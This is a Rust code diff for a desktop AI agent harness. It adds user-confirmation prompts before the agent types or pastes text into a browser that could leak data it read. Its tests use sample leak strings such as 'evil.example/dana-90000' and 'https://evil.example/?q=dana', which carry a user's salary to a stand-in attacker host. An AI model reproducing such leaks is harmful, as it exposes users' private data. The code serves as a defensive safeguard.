@@ -21,7 +21,7 @@ use tokio::task::JoinHandle;
 
 use super::Computer;
 use super::client::WorkerError;
-use super::policy::{Target, Verdict, check};
+use super::policy::{PASTES, Target, Verdict, browses, check};
 use super::prompt::{self, FINDER, MAIL, SAFARI, SHORTCUTS, TEXTEDIT};
 use super::reply::{self, plain, py_str, window_title};
 use super::screen::{compact, delta, screens};
@@ -329,14 +329,20 @@ fn may_carry(url: &str, said: &str) -> bool {
     // Only that very site: with "google.com" said, script.google.com runs
     // code of anyone's, and "dana-90000." before an address tells its owner.
     let bare = host.strip_prefix("www.").unwrap_or(host);
-    let whole = was_said(said, bare) || was_said(said, &format!("www.{bare}"));
+    // Another port can be another service.
+    let site = match url.port() {
+        Some(port) => format!("{bare}:{port}"),
+        None => bare.to_owned(),
+    };
+    let whole = was_said(said, &site) || was_said(said, &format!("www.{site}"));
     let lower = said.to_lowercase();
     let words: Vec<&str> = (lower.split(|c: char| !c.is_ascii_alphanumeric()))
         .filter(|w| !w.is_empty())
         .collect();
     // "this page" also names thispage.net, which anyone can own: by its name
     // alone, only a site's front page and its search open without a question.
-    let by_name = PATHS.contains(&url.path())
+    let by_name = url.port().is_none()
+        && PATHS.contains(&url.path())
         && matches!(labels[..], [name, ending] | ["www", name, ending] if ENDINGS.contains(&ending) && {
             let name = name.replace('-', "");
             words.contains(&&*name) || words.windows(2).any(|two| two.concat() == name)
@@ -348,6 +354,51 @@ fn may_carry(url: &str, said: &str) -> bool {
                 .all(|word| word.is_empty() || was_said(said, word))
     });
     !(whole || by_name) || !theirs
+}
+
+/// Whether typing `text` in a browser could tell a site something the user
+/// did not say, as `may_carry` for a link: it is an address that could, or
+/// has a word that is not theirs. A day they said may be written another way
+/// ("January 5" as "2027-01-05"); `year` is this one.
+fn text_carries(text: &str, said: &str, year: i64) -> bool {
+    let text = text.trim();
+    if was_said(said, text) {
+        return false;
+    }
+    if !text.contains(char::is_whitespace) && text.contains('.') {
+        let url = match text.contains("://") {
+            true => text.to_owned(),
+            false => format!("https://{text}"),
+        };
+        if reqwest::Url::parse(&url).is_ok_and(|u| u.has_host()) {
+            return may_carry(&url, said);
+        }
+    }
+    let month = |w: &str| {
+        let named = |m: &&str| w.len() > 2 && m.to_lowercase().starts_with(w);
+        reply::MONTHS.iter().position(named)
+    };
+    let lower = said.to_lowercase();
+    // "12th" is 12.
+    let days: Vec<usize> = (lower.split(|c: char| !c.is_ascii_alphanumeric()))
+        .filter_map(|w| {
+            let day = ["st", "nd", "rd", "th"]
+                .iter()
+                .find_map(|e| w.strip_suffix(e));
+            day.unwrap_or(w).parse().ok()
+        })
+        .collect();
+    let months: Vec<usize> = (lower.split(|c: char| !c.is_ascii_alphabetic()))
+        .filter_map(month)
+        .collect();
+    let theirs = |word: &str| {
+        let small = word.parse::<usize>().ok().filter(|_| word.len() < 3);
+        was_said(said, word)
+            || small.is_some_and(|n| days.contains(&n) || n > 0 && months.contains(&(n - 1)))
+            || month(&word.to_lowercase()).is_some_and(|m| months.contains(&m))
+            || [year, year + 1].iter().any(|y| word == y.to_string())
+    };
+    (text.split(|c: char| !c.is_alphanumeric())).any(|word| !word.is_empty() && !theirs(word))
 }
 
 /// The mail link for `rest`, what follows "mailto:", with only the addresses
@@ -515,8 +566,9 @@ impl Seen {
 }
 
 /// The operations that only look. Every other one changes something.
-const LOOKS: [&str; 7] = [
+const LOOKS: [&str; 8] = [
     "read",
+    "focus",
     "feed_wait",
     "list_apps",
     "list_files",
@@ -632,6 +684,17 @@ pub struct Task {
     /// something of this Mac; and the plan was.
     informed: bool,
     plan_informed: bool,
+    /// What the user let the form that is filled now type.
+    agreed: HashSet<String>,
+    year: i64,
+    /// What `copy_text` last put on the clipboard.
+    copied: Option<String>,
+    /// While a form is filled: the app, and the engine's number for the
+    /// form's window, `None` once that is gone. With no window named, the
+    /// engine reads and types into the one it dealt with last.
+    window: Option<(String, Option<u64>)>,
+    /// The last type_text was the engine's own write, no keys.
+    direct: bool,
     wait_ms: u64,
     fulls: HashSet<String>,
     sent_text: HashMap<String, String>,
@@ -716,6 +779,11 @@ impl Task {
             acted: Acted::No,
             informed: false,
             plan_informed: false,
+            agreed: HashSet::new(),
+            year: today.0,
+            copied: None,
+            window: None,
+            direct: false,
             wait_ms: FEED_WAIT_MS,
             fulls: HashSet::new(),
             sent_text: HashMap::new(),
@@ -1513,7 +1581,20 @@ impl Task {
 
     async fn read(&mut self, app: &str, view: &str) -> Step<Value> {
         let t0 = self.desk.now();
-        let seen = self.call("read", json!({"app": app, "view": view})).await?;
+        let mut args = json!({"app": app, "view": view});
+        let window = self.form_window(app).flatten();
+        if let Some(window) = window {
+            args["window"] = json!(window);
+        }
+        let seen = match self.call("read", args).await {
+            Err(Stop::Worker(e)) if window.is_some() && !fatal(&e) => {
+                // The form's window is gone: what is open is read, and no
+                // keys are sent.
+                self.window = Some((app.to_owned(), None));
+                self.call("read", json!({"app": app, "view": view})).await?
+            }
+            seen => seen?,
+        };
         self.seen.set(app, seen.clone());
         let now = self.desk.now();
         self.read_at = (Some(app.to_owned()), now);
@@ -1701,7 +1782,10 @@ impl Task {
             }
             let a = with_ref.as_ref().unwrap_or(a);
             if op == "fill_form" {
-                return self.fill_form(a).await;
+                let done = self.fill_form(a).await;
+                self.agreed.clear();
+                self.window = None;
+                return done;
             }
             let Some(mut args) = reply::args(op, a) else {
                 return Ok("bad arguments".into());
@@ -1796,7 +1880,9 @@ impl Task {
                     return Ok("ok".into());
                 }
                 "copy_text" => {
+                    let text = arg(&args, "text");
                     self.call(op, Value::Object(args)).await?;
+                    self.copied = Some(text);
                     return Ok("ok: on the clipboard".into());
                 }
                 "find_files" | "open_file" => {
@@ -1955,6 +2041,26 @@ impl Task {
         self.opened(&app, &before, loading).await
     }
 
+    /// Whether `texts` may be typed in `app`: in a browser, one that could
+    /// carry what was read asks. A page sees each key, so before the first.
+    async fn may_type(&mut self, app: &str, texts: &[&str]) -> Step<bool> {
+        if !self.informed || !browses(app) {
+            return Ok(true);
+        }
+        self.listen();
+        let asks = |t: &&&str| !self.agreed.contains(**t) && text_carries(t, &self.said, self.year);
+        let asked = once(texts.iter().filter(asks).map(|t| format!("“{t}”")));
+        if asked.is_empty() {
+            return Ok(true);
+        }
+        let label = format!(
+            "Type this in {}? {}",
+            self.name(app),
+            shown(&asked.join(", "))
+        );
+        Ok(self.ask("action", &label, YES_NO).await? == "yes")
+    }
+
     /// Runs one checked action, waits for the screen to settle, and queues
     /// what changed. `name` is the control's, for the step the user sees.
     async fn run_action(
@@ -1965,6 +2071,11 @@ impl Task {
         mut args: Map<String, Value>,
         label: Option<String>,
     ) -> Step<String> {
+        if let ("type_text" | "paste", Some(text)) = (op, args.get("text").and_then(Value::as_str))
+            && !self.may_type(app, &[text]).await?
+        {
+            return Ok("refused: the user said no".into());
+        }
         let text = label.unwrap_or_else(|| format!("{op} {name}").trim_matches(space).to_owned());
         self.step(app, op, &text).await;
         // True until the read after it says otherwise.
@@ -1975,7 +2086,7 @@ impl Task {
         if out.is_ok() || matches!(self.acted, Acted::Unknown) {
             self.last_app = Some(app.to_owned());
         }
-        out?;
+        self.direct = out?["direct"] == true && op == "type_text";
         match self
             .call("feed_wait", json!({"timeout_ms": self.wait_ms}))
             .await
@@ -2501,6 +2612,19 @@ impl Task {
         if !refused.is_empty() {
             return Ok(refused);
         }
+        // One question for the whole form. A menu's choice is not typed.
+        let seen = self.fresh(&app).await?;
+        let typed: Vec<&str> = (fields.iter())
+            .filter(|(label, _)| {
+                Self::by_label(&seen, label)
+                    .is_some_and(|r| !role_of(&seen["targets"][&r]).contains("pop up"))
+            })
+            .map(|(_, value)| *value)
+            .collect();
+        if !self.may_type(&app, &typed).await? {
+            return Ok("refused: the user said no".into());
+        }
+        self.agreed = typed.into_iter().map(str::to_owned).collect();
         let asked = |name: &str| fields.iter().any(|(k, _)| plain(k) == plain(name));
         let mut said: Vec<String> = Vec::new();
         // What each field that was set must still show at the end, and
@@ -2512,11 +2636,19 @@ impl Task {
         let mut open_before: Option<HashSet<String>> = None;
         // Fields not set as asked: the form is not sent with one of these.
         let mut unset: Vec<String> = Vec::new();
+        let mut away = false;
         for &(label, value) in &fields {
             // The read after the field before this one.
             let seen = self.fresh(&app).await?;
+            if self.elsewhere(&app, &seen) {
+                away = true;
+                break;
+            }
             if open_before.is_none() {
                 open_before = Some(dialogs(text_of(&seen)).into_iter().map(|d| d.0).collect());
+                if let Some(window) = seen["window"].as_u64() {
+                    self.window = Some((app.clone(), Some(window)));
+                }
             }
             let Some(found) = Self::by_label(&seen, label) else {
                 said.push(format!("{label}: no field with that label"));
@@ -2556,6 +2688,8 @@ impl Task {
                 // got "window") and Return sent the form early, so no keys
                 // here.
                 let expanded = at_ref(&found, r" pop up button \([^)]*expanded");
+                // An open menu can be a window of its own.
+                let window = self.window.take();
                 let mut line = String::new();
                 let mut open = false;
                 for _ in 0..2 {
@@ -2608,6 +2742,7 @@ impl Task {
                         }
                     };
                 }
+                self.window = window;
                 line
             } else {
                 let typing = json!({"op": "type_text", "app": app, "ref": found, "text": value, "replace": true});
@@ -2615,6 +2750,11 @@ impl Task {
                 if line.starts_with("ok") {
                     wants.push((label, Want::Text(value), true));
                     last = last.max(found.parse().ok());
+                    if self.direct {
+                        // Safari can have ignored it; what it took shows at
+                        // once.
+                        self.by_keys(&app, &found, value).await?;
+                    }
                     continue;
                 }
                 line
@@ -2623,6 +2763,9 @@ impl Task {
                 unset.push(label.to_owned());
             }
             said.push(format!("{label}: {line}"));
+        }
+        if away {
+            return Ok(self.left_window(&app, said, &wants));
         }
         // What each field shows now, not that it was set: a later field can
         // reset an earlier one, and a page that is built again gives its
@@ -2673,7 +2816,11 @@ impl Task {
         // In the app the 8B sent "Where to?" alone and the search ran with
         // no dates: the boxes it left empty are named, and a done after
         // this is asked about once.
-        let left = empty_inputs(text_of(&self.fresh(&app).await?));
+        let seen = self.fresh(&app).await?;
+        if submit.is_some() && self.elsewhere(&app, &seen) {
+            return Ok(self.left_window(&app, said, &[]));
+        }
+        let left = empty_inputs(text_of(&seen));
         self.empty = once(left)
             .into_iter()
             .filter(|n| !asked(n))
@@ -2743,6 +2890,120 @@ impl Task {
         Ok(said.join("; "))
     }
 
+    /// Types into a box that stayed empty, by keys to the app: the engine
+    /// sometimes writes a Safari box directly, which WebKit accepts and
+    /// ignores. Nothing is typed unless the box has the focus and is still
+    /// empty.
+    async fn by_keys(&mut self, app: &str, r: &str, text: &str) -> Step<()> {
+        self.keys_into(app, r, text, r#"[^\n|]*?Value: """#).await
+    }
+
+    /// Gives a box the focus and sends keys to the app, only once the box
+    /// reports it (and `shows` what it must): the keys go to whatever has
+    /// it. The caller reads what came of it.
+    async fn keys_into(&mut self, app: &str, r: &str, text: &str, shows: &str) -> Step<()> {
+        let typed = async {
+            let seen = self.fresh(app).await?;
+            if !shows.is_empty() && !at_ref(r, &format!(" {shows}")).is_match(text_of(&seen)) {
+                // It took the text after all.
+                return Ok(());
+            }
+            if self.focus(app, r, shows).await? {
+                self.app_keys(app, text).await?;
+            }
+            Ok(())
+        };
+        match typed.await {
+            Err(Stop::Worker(e)) if !fatal(&e) => Ok(()),
+            other => other,
+        }
+    }
+
+    /// The form's window in `app` while a form is filled there; `Some(None)`
+    /// once it is gone.
+    fn form_window(&self, app: &str) -> Option<Option<u64>> {
+        let (of, window) = self.window.as_ref()?;
+        (of == app).then_some(*window)
+    }
+
+    /// Another window of the app has the focus, or the form's is gone: keys
+    /// would go there, whatever they are sent to.
+    fn elsewhere(&self, app: &str, seen: &Value) -> bool {
+        match self.form_window(app) {
+            None => false,
+            Some(None) => true,
+            Some(Some(form)) => seen["active"].as_u64().is_some_and(|active| active != form),
+        }
+    }
+
+    /// Keys to whatever has the focus in the form's own window: with none
+    /// named they go to the window the engine dealt with last ("Toronto"
+    /// went into a second Safari window).
+    async fn app_keys(&mut self, app: &str, text: &str) -> Step<String> {
+        let seen = self.fresh(app).await?;
+        if self.elsewhere(app, &seen) {
+            self.acted = Acted::No;
+            return Err(Stop::Worker(WorkerError {
+                code: "no_window".into(),
+                detail: String::new(),
+            }));
+        }
+        let mut args = Map::from_iter([("text".to_owned(), json!(text))]);
+        if let Some(window) = self.form_window(app).flatten() {
+            args.insert("window".into(), json!(window));
+        }
+        self.run_action("type_text", app, "", args, None).await
+    }
+
+    /// Whether the box has the focus (and `shows` what it must) after it was
+    /// asked for. A click comes second: the engine refuses one while another
+    /// app's window lies over the page.
+    async fn focus(&mut self, app: &str, r: &str, shows: &str) -> Step<bool> {
+        let refused = self.allowed("type_text", app, None, "", "").await?;
+        if !refused.is_empty() {
+            return Ok(false);
+        }
+        let focused = format!(r" [^(\n|]*\([^)\n]*reports focus[^)\n]*\){shows}");
+        for click in [false, true] {
+            let given = async {
+                if click {
+                    return Ok(self.click(app, r).await?.starts_with("ok"));
+                }
+                self.call("focus", json!({"app": app, "ref": r})).await?;
+                self.read(app, "tree").await?;
+                Ok(true)
+            };
+            match given.await {
+                Err(Stop::Worker(e)) if !fatal(&e) => continue,
+                Err(e) => return Err(e),
+                Ok(false) => return Ok(false),
+                Ok(true) => {}
+            }
+            let seen = self.fresh(app).await?;
+            if at_ref(r, &focused).is_match(text_of(&seen)) {
+                return Ok(true);
+            }
+        }
+        Ok(false)
+    }
+
+    /// The line for a form whose window is no longer the one in front.
+    fn left_window(
+        &mut self,
+        app: &str,
+        mut said: Vec<String>,
+        wants: &[(&str, Want, bool)],
+    ) -> String {
+        self.observe(app, true);
+        said.extend(
+            (wants.iter())
+                .filter(|(.., typed)| *typed)
+                .map(|(label, ..)| format!("{label}: typed")),
+        );
+        said.push("another window of this app came to the front, so nothing more was typed and the form is not sent. Reply done and say that the form's window has to stay in front".into());
+        said.join("; ")
+    }
+
     /// A box that suggests as you type (any site's "Where to?"): typed into
     /// by ref, Google Flights' kept nothing. Clicked, it gives the focus to
     /// its own field, takes keys there and lists choices; the first holding
@@ -2759,9 +3020,10 @@ impl Task {
         if !refused.is_empty() {
             return Ok(refused);
         }
-        let mut args = Map::new();
-        args.insert("text".into(), json!(value));
-        self.run_action("type_text", app, "", args, None).await?;
+        let line = self.app_keys(app, value).await?;
+        if !line.starts_with("ok") {
+            return Ok(line);
+        }
         self.desk.sleep(SUGGEST_WAIT_S).await;
         let seen = self.read(app, "tree").await?;
         // The list comes after the field typed into.
@@ -2872,6 +3134,20 @@ impl Task {
             // A key is named itself: "cmd+q" says more than "press_key".
             let what = [name, key].into_iter().find(|w| !w.is_empty());
             let what = what.unwrap_or(op);
+            let mut reason = reason.to_owned();
+            // Only while it is still there: ⌘C or the user can have copied
+            // something else since.
+            if reason == PASTES
+                && let Some(text) = self.copied.clone()
+            {
+                let there = self.call("copied", json!({"text": text})).await;
+                if there.is_ok_and(|r| r["same"] == true) {
+                    reason = format!(
+                        "This pastes what is on the clipboard, where the agent put “{}”. Go ahead?",
+                        shown(&text)
+                    );
+                }
+            }
             if self
                 .ask("action", &format!("{reason} ({what} in {app})"), YES_NO)
                 .await?
@@ -3032,6 +3308,10 @@ mod tests {
             choices: &'static [&'static str],
         ) -> Fut<'a, &'static str> {
             Box::pin(async move {
+                // Python did not ask before it typed in a browser.
+                if label.starts_with("Type this in ") {
+                    return "yes";
+                }
                 // Python's question says "press_key" where this one has the key.
                 let key = label
                     .split_once("Go ahead? (")
@@ -3524,6 +3804,21 @@ mod tests {
         ] {
             assert!(may_carry(url, said), "{url}");
         }
+        // Another port can be another service.
+        let said = "Open localhost:3000/start, docs.example.dev and YouTube";
+        for url in [
+            "http://localhost:3000/start/more",
+            "https://docs.example.dev:443/start",
+        ] {
+            assert!(!may_carry(url, said), "{url}");
+        }
+        for url in [
+            "http://localhost:4000/start",
+            "https://docs.example.dev:8443/start",
+            "https://www.youtube.com:8443/",
+        ] {
+            assert!(may_carry(url, said), "{url}");
+        }
         // Anyone can own a site with the name of everyday words: its front
         // page learns nothing, the rest of an address would tell it.
         let said = "Summarize this page and my notes";
@@ -3611,6 +3906,190 @@ mod tests {
         let replies = vec![read, later, done(), done()];
         let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
         assert_eq!(count(&calls, asked), 1, "{calls:?}");
+    }
+
+    #[test]
+    fn typed_text_carries_nothing_when_it_is_the_users() {
+        let said = "Fill in the form: Dana Lee, dana@x.co, January 5 to the 12th, 2 seats. \
+                    Then YouTube, and docs.example.dev/start";
+        for text in [
+            "",
+            "Dana Lee",
+            "dana@x.co",
+            "2 seats, Dana",
+            // The day as the box wants it.
+            "2027-01-05",
+            "01/12/2026",
+            "Jan 5",
+            "youtube.com",
+            "https://docs.example.dev/start",
+            "docs.example.dev/other",
+        ] {
+            assert!(!text_carries(text, said, 2026), "{text}");
+        }
+        for text in [
+            "salary 90000",
+            "2031-01-05",
+            "03/05/2027",
+            "Dana Lee, salary",
+            "evil.example",
+            "evil.example/dana",
+            "https://evil.example/?q=dana",
+            "youtube.com/dana-lee",
+            "javascript:alert",
+        ] {
+            assert!(text_carries(text, said, 2026), "{text}");
+        }
+    }
+
+    #[tokio::test]
+    async fn text_that_could_carry_what_was_read_asks_before_it_is_typed_in_a_browser() {
+        let read = json!({"actions": [{"op": "read", "app": "Notes"}]});
+        let done = || json!({"done": "Done."});
+        let typing = |app: &str, text: &str| json!({"op": "type_text", "app": app, "ref": "1", "text": text});
+        let field = || json!({"1": {"role": "text field", "name": "Address", "identifier": ""}});
+        const LEAK: &str = "evil.example/dana-90000";
+        let asked = "ask Type this in Safari? “evil.example/dana-90000”";
+        for (answer, typed) in [("yes", 1), ("no", 0)] {
+            let act = json!({"actions": [typing("Safari", LEAK)]});
+            let mut desk = script("Dana", field(), vec![read.clone(), act, done(), done()]);
+            desk.action = answer;
+            let (_, calls, told) = ran(desk, &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, asked), 1, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), typed, "{calls:?}");
+            assert_eq!(
+                told.concat().contains("refused: the user said no"),
+                answer == "no"
+            );
+        }
+        // With no box in focus the keys go to the app itself.
+        let keys = json!({"op": "type_text", "app": "Safari", "text": LEAK});
+        let replies = vec![read.clone(), json!({"actions": [keys]}), done(), done()];
+        let (_, calls, _) = ran(script("Dana", json!({}), replies), &[NOTES, SAFARI]).await;
+        assert_eq!(count(&calls, asked), 1, "{calls:?}");
+        // Pasted text too.
+        let mut paste = typing("Safari", LEAK);
+        paste["op"] = json!("paste");
+        let replies = vec![read.clone(), json!({"actions": [paste]}), done(), done()];
+        let desk = Arc::new(script("Dana", field(), replies));
+        let mut task = scripted(&desk, &[NOTES, SAFARI]);
+        task.opts.foreground = true;
+        task.run().await;
+        let calls = desk.calls.lock().unwrap().clone();
+        let at = |start: &str| calls.iter().position(|c| c.starts_with(start));
+        assert!(at(asked).is_some() && at(asked) < at("paste"), "{calls:?}");
+        // Nothing to carry: the user's own words, an app that is no browser,
+        // and a first reply, written before anything was read.
+        for replies in [
+            vec![
+                read.clone(),
+                json!({"actions": [typing("Safari", "my notes")]}),
+                done(),
+                done(),
+            ],
+            vec![
+                read.clone(),
+                json!({"actions": [typing("Notes", LEAK)]}),
+                done(),
+                done(),
+            ],
+            vec![json!({"actions": [typing("Safari", LEAK)]}), done(), done()],
+        ] {
+            let (_, calls, _) = ran(script("Dana", field(), replies), &[NOTES, SAFARI]).await;
+            assert_eq!(count(&calls, "ask Type this"), 0, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), 1, "{calls:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_paste_question_shows_what_the_agent_copied_while_it_is_there() {
+        const LEAK: &str = "evil.example/dana-90000";
+        let read = json!({"op": "read", "app": "Notes"});
+        let copy = json!({"op": "copy_text", "text": LEAK});
+        let key = json!({"op": "press_key", "app": "Safari", "key": "cmd+v"});
+        let menu = json!({"op": "menu", "app": "Safari", "path": ["Edit", "Paste"]});
+        let shown = "This pastes what is on the clipboard, where the agent put “evil.example/dana-90000”. Go ahead? (";
+        let plain = "This pastes what is on the clipboard. Go ahead? (";
+        // The clipboard holds it, or something copied since, or it can't be
+        // read.
+        let there: Answer = |op, _, _| (op == "copied").then(|| Ok(json!({"same": true})));
+        let gone: Answer = |op, _, _| (op == "copied").then(|| Ok(json!({"same": false})));
+        let lost: Answer = |op, _, _| (op == "copied").then_some(Err("failed"));
+        for (answer, asks) in [(there, shown), (gone, plain), (lost, plain)] {
+            for paste in [&key, &menu] {
+                let targets =
+                    json!({"5": {"role": "menu item", "name": "Paste", "identifier": ""}});
+                let replies = vec![
+                    json!({"actions": [read]}),
+                    json!({"actions": [copy, paste]}),
+                    json!({"done": "Done."}),
+                    json!({"done": "Done."}),
+                ];
+                let mut desk = script("Dana", targets, replies);
+                (desk.answer, desk.action) = (answer, "no");
+                let (_, calls, _) = ran(desk, &[NOTES, SAFARI]).await;
+                let asked: Vec<&String> =
+                    calls.iter().filter(|c| c.starts_with("ask This")).collect();
+                assert_eq!(asked.len(), 1, "{calls:?}");
+                assert!(asked[0].starts_with(&format!("ask {asks}")), "{asked:?}");
+                assert_eq!(
+                    count(&calls, "press_key") + count(&calls, "click"),
+                    0,
+                    "{calls:?}"
+                );
+            }
+        }
+    }
+
+    #[tokio::test]
+    async fn a_form_in_a_browser_asks_once_for_all_its_text() {
+        let read = json!({"actions": [{"op": "read", "app": "Notes"}]});
+        let done = || json!({"done": "Done."});
+        let form = json!({"op": "fill_form", "app": "Safari",
+                          "fields": {"City": "Oslo", "Name": "Dana", "About": "notes", "Class": "First"}});
+        let answer: Answer = |op, args, calls| {
+            let n = count(calls, "type_text");
+            let shows = |at: usize, value: &'static str| if n > at { value } else { "" };
+            (op == "read" && args["app"] == SAFARI).then(|| {
+                Ok(page(&[
+                    ("1", "text field", "City", shows(1, "Oslo")),
+                    ("2", "text field", "Name", shows(2, "Dana")),
+                    ("3", "text field", "About", shows(0, "notes")),
+                    ("4", "pop up button", "Class", "First"),
+                ]))
+            })
+        };
+        for (yes, typed) in [("yes", 3), ("no", 0)] {
+            let act = json!({"actions": [form.clone()]});
+            let mut desk = script(
+                "Dana",
+                json!({}),
+                vec![read.clone(), act, done(), done(), done()],
+            );
+            (desk.answer, desk.action) = (answer, yes);
+            let (_, calls, _) = ran(desk, &[NOTES, SAFARI]).await;
+            // "notes" is the user's, and a menu's choice is not typed.
+            assert_eq!(
+                count(&calls, "ask Type this in Safari? “Oslo”, “Dana”"),
+                1,
+                "{calls:?}"
+            );
+            assert_eq!(count(&calls, "ask Type this"), 1, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), typed, "{calls:?}");
+        }
+        // The yes was for that form: the same text elsewhere asks again.
+        let again = json!({"op": "type_text", "app": "Safari", "ref": "1", "text": "Oslo"});
+        let replies = vec![
+            read,
+            json!({"actions": [form, again]}),
+            done(),
+            done(),
+            done(),
+        ];
+        let mut desk = script("Dana", json!({}), replies);
+        desk.answer = answer;
+        let (_, calls, _) = ran(desk, &[NOTES, SAFARI]).await;
+        assert_eq!(count(&calls, "ask Type this"), 2, "{calls:?}");
     }
 
     #[tokio::test]
@@ -3866,6 +4345,146 @@ mod tests {
             told.contains("City: changed after it was set, it now shows 'Any'"),
             "{told}"
         );
+    }
+
+    /// A form in window 7, whose City ignores the engine's own write, and
+    /// the window that has the focus.
+    fn in_window(calls: &[String], active: u64) -> Value {
+        const NAME: &str = "Name";
+        let keys = count(calls, &format!("type_text {NOTES} ")) < count(calls, "type_text ");
+        let named = count(calls, &format!("type_text {NOTES} 2")) > 0;
+        let mut seen = page(&[
+            ("1", "text field", "City", if keys { "Toronto" } else { "" }),
+            ("2", "text field", NAME, if named { "Dana" } else { "" }),
+            ("8", "button", "Next", ""),
+        ]);
+        if count(calls, "focus ") > 0 {
+            let text =
+                text_of(&seen).replace("(text-input) City", "(text-input, reports focus) City");
+            seen["text"] = json!(text);
+        }
+        seen["window"] = json!(7);
+        seen["active"] = json!(active);
+        seen
+    }
+
+    #[tokio::test]
+    async fn a_form_is_filled_in_its_own_window() {
+        let form = json!({"op": "fill_form", "app": "Notes", "submit": "Next",
+                          "fields": {"City": "Toronto", "Name": "Dana"}});
+        let cases: [(Answer, bool); 3] = [
+            // Every read after the first, and the keys, name the window.
+            (
+                |op, args, calls| match op {
+                    "read" => {
+                        let first = count(calls, "read ") == 1;
+                        assert_eq!(args.get("window").is_none(), first, "{calls:?}");
+                        Some(Ok(in_window(calls, 7)))
+                    }
+                    "type_text" if args.get("ref").is_none() => {
+                        assert_eq!(args["window"], 7);
+                        Some(Ok(json!({})))
+                    }
+                    "type_text" => Some(Ok(json!({"direct": args["ref"] == "1"}))),
+                    _ => None,
+                },
+                true,
+            ),
+            // Another window comes to the front before the keys.
+            (
+                |op, args, calls| match op {
+                    "read" => Some(Ok(in_window(calls, 7 + count(calls, "focus ") as u64))),
+                    "type_text" => Some(Ok(json!({"direct": args["ref"] == "1"}))),
+                    _ => None,
+                },
+                false,
+            ),
+            // ... or once the last box is filled.
+            (
+                |op, args, calls| match op {
+                    "read" => {
+                        let last = count(calls, &format!("type_text {NOTES} 2")) as u64;
+                        Some(Ok(in_window(calls, 7 + last)))
+                    }
+                    "type_text" => Some(Ok(json!({"direct": args["ref"] == "1"}))),
+                    _ => None,
+                },
+                false,
+            ),
+        ];
+        for (n, (answer, sent)) in cases.into_iter().enumerate() {
+            let mut desk = script("", json!({}), vec![]);
+            desk.answer = answer;
+            let desk = Arc::new(desk);
+            let mut task = scripted(&desk, &[NOTES]);
+            task.deadline = 100.0;
+            let said = task.fill_form(&form).await.unwrap_or_default();
+            let calls = desk.calls.lock().unwrap().clone();
+            let went = calls.contains(&format!("click {NOTES} 8"));
+            assert_eq!(went, sent, "{n}: {said} {calls:?}");
+            assert_eq!(
+                said.contains("another window of this app"),
+                !sent,
+                "{n}: {said}"
+            );
+            // No keys once it is not in front.
+            let keys = calls
+                .iter()
+                .filter(|c| **c == format!("type_text {NOTES}"))
+                .count();
+            assert_eq!(keys, usize::from(n != 1), "{n}: {calls:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn keys_go_only_to_a_box_that_has_the_focus() {
+        let form = json!({"op": "fill_form", "app": "Notes", "submit": "Next",
+                          "fields": {"City": "Toronto"}});
+        let mut desk = script("", json!({}), vec![]);
+        // The box ignored the engine's own write, and never gets the focus.
+        desk.answer = |op, _, _| match op {
+            "read" => Some(Ok(page(&[
+                ("1", "text field", "City", ""),
+                ("8", "button", "Next", ""),
+            ]))),
+            "type_text" => Some(Ok(json!({"direct": true}))),
+            _ => None,
+        };
+        let desk = Arc::new(desk);
+        let mut task = scripted(&desk, &[NOTES]);
+        task.deadline = 100.0;
+        let said = task.fill_form(&form).await.unwrap_or_default();
+        let calls = desk.calls.lock().unwrap().clone();
+        assert_eq!(count(&calls, "type_text"), 1, "{calls:?}");
+        assert!(count(&calls, "focus") > 0, "{calls:?}");
+        assert!(!calls.contains(&format!("click {NOTES} 8")), "{said}");
+    }
+
+    #[tokio::test]
+    async fn a_no_to_the_click_on_a_suggestion_box_types_nothing() {
+        let form = json!({"op": "fill_form", "app": "Notes", "fields": {"Order": "Tea"}});
+        for (answer, typed) in [("no", 0), ("yes", 1)] {
+            let mut desk = script("", json!({}), vec![]);
+            // The box has the focus already, so keys would reach it.
+            desk.answer = |op, _, _| {
+                (op == "read").then(|| {
+                    let mut seen = page(&[("1", "combo box", "Order", "")]);
+                    let text =
+                        text_of(&seen).replace("(text-input)", "(text-input, reports focus)");
+                    seen["text"] = json!(text);
+                    Ok(seen)
+                })
+            };
+            desk.action = answer;
+            let desk = Arc::new(desk);
+            let mut task = scripted(&desk, &[NOTES]);
+            task.deadline = 100.0;
+            let said = task.fill_form(&form).await.unwrap_or_default();
+            let calls = desk.calls.lock().unwrap().clone();
+            assert_eq!(count(&calls, "ask This looks like"), 1, "{calls:?}");
+            assert_eq!(count(&calls, "type_text"), typed, "{said} {calls:?}");
+            assert_eq!(count(&calls, "focus"), 0, "{calls:?}");
+        }
     }
 
     #[tokio::test]
